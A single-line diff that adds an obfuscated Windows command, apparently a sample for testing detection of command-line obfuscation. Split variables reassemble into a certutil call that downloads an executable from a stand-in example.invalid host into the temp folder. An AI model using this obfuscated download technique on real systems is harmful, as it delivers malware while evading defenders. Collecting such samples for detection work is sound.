@@ -1,0 +1,1 @@
+cmd.exe /C"set pT=-urlcache -split -f http://files&&set xUol= &&set pH=le.invali&&set xMmt=rtutil &&set 8y=e&&set Wz=.examp&&set MxPU=xe&&set Hw=d/a.ex&&set IOAn=%TEMP%\a.e&&set OWU=ce&&call set il=%OWU%%xMmt%%pT%%Wz%%pH%%Hw%%8y%%xUol%%IOAn%%MxPU%&&call echo %il%"|cmd.exe
